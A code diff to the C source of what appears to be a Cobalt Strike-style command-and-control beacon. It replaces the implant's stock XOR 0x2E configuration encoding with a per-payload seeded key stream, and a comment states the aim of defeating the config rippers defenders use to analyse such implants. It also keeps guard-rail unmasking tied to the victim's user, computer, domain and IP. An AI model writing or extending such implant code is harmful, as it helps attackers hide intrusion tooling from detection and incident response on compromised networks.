@@ -8,6 +8,7 @@
 #include "beacon.h"
 #include "track_memory.h"
 #include "datastore.h"
+#include "lit.h"     /* XLIT_MUL / XLIT_ADD: the step of the config block's key stream */
 
 #pragma comment(lib, "ws2_32.lib")
 
@@ -52,9 +53,31 @@ unsigned int setting_length(int field) {
 
 /* 4.9.1 TeamServer writes exactly Settings.PATCH_SIZE bytes at AAAABBBB
  * (see BeaconPayload.java / Settings.java). The template allocation is larger
- * so 4.5's 4096-byte blob still fits. Checksum and XOR 0x2E cover this length. */
+ * so 4.5's 4096-byte blob still fits. Checksum and the key stream cover this
+ * length. */
 #define SETTINGS_BLOB_SIZE 6144
 #define GUARD_BLOB_SIZE    2048
+
+/* raw-first step 2 (2026-12-06): the block is not XOR 0x2E any more - the
+ * stock encoding, the one every config ripper starts with. The last 8 bytes
+ * are a seed each payload gets of its own (BeaconPayload: random bytes,
+ * written before the checksum is taken); everything before them is XORed
+ * with a key stream stepped once per byte from that seed, the top byte of
+ * the state the key - the step lit.h uses. The team server masks the whole
+ * block, seed included, so the seed is read after the guard rails come off
+ * and before the stream is applied. Reference: _re/cfg_stream.py. */
+#define SETTINGS_SEED_SIZE 8
+
+static void settings_unstream(unsigned char * block, int len) {
+	unsigned long long h;
+	int x;
+
+	memcpy(&h, block + len - SETTINGS_SEED_SIZE, sizeof(h));
+	for (x = 0; x < len - SETTINGS_SEED_SIZE; x++) {
+		h = h * XLIT_MUL + XLIT_ADD;
+		block[x] = (unsigned char)(block[x] ^ (unsigned char)(h >> 56));
+	}
+}
 
 #define GUARD_USER             5
 #define GUARD_COMPUTER         6
@@ -409,7 +432,6 @@ static void parse_tlv_table(setting * table, int ntable, char * blob, int bloble
 }
 
 void settings_init(void * bptr) {
-	int x;
 	char user[256];
 	char computer[256];
 	char domain[256];
@@ -469,16 +491,15 @@ void settings_init(void * bptr) {
 		parse_tlv_table(guard_settings, 128, (char *)guard_work, GUARD_BLOB_SIZE);
 		memset(guard_work, 0, sizeof(guard_work));
 
-		/* Reverse of BeaconPayload hashWithUsername/Computer/Domain/LocalIP
-		 * (those run after XOR 0x2E, so unmask BEFORE the 0x2E pass). */
-		unmask_with_ip((unsigned char *)myargs, SETTINGS_BLOB_SIZE, ip_nbo, guard_int(GUARD_LOCAL_IP));
-		unmask_with_name((unsigned char *)myargs, SETTINGS_BLOB_SIZE, domain, guard_short(GUARD_DOMAIN));
-		unmask_with_name((unsigned char *)myargs, SETTINGS_BLOB_SIZE, computer, guard_short(GUARD_COMPUTER));
-		unmask_with_name((unsigned char *)myargs, SETTINGS_BLOB_SIZE, user, guard_short(GUARD_USER));
+	/* Reverse of BeaconPayload hashWithUsername/Computer/Domain/LocalIP
+	 * (those run after the key stream, so unmask BEFORE it). */
+	unmask_with_ip((unsigned char *)myargs, SETTINGS_BLOB_SIZE, ip_nbo, guard_int(GUARD_LOCAL_IP));
+	unmask_with_name((unsigned char *)myargs, SETTINGS_BLOB_SIZE, domain, guard_short(GUARD_DOMAIN));
+	unmask_with_name((unsigned char *)myargs, SETTINGS_BLOB_SIZE, computer, guard_short(GUARD_COMPUTER));
+	unmask_with_name((unsigned char *)myargs, SETTINGS_BLOB_SIZE, user, guard_short(GUARD_USER));
 	}
 
-	for (x = 0; x < SETTINGS_BLOB_SIZE; x++)
-		myargs[x] = (char)(myargs[x] ^ 0x2E);
+	settings_unstream((unsigned char *)myargs, SETTINGS_BLOB_SIZE);
 
 	if (guard_patched && guard_int(GUARD_PAYLOAD_CHECKSUM) != 0) {
 		unsigned int expect = guard_int(GUARD_PAYLOAD_CHECKSUM) - 1;
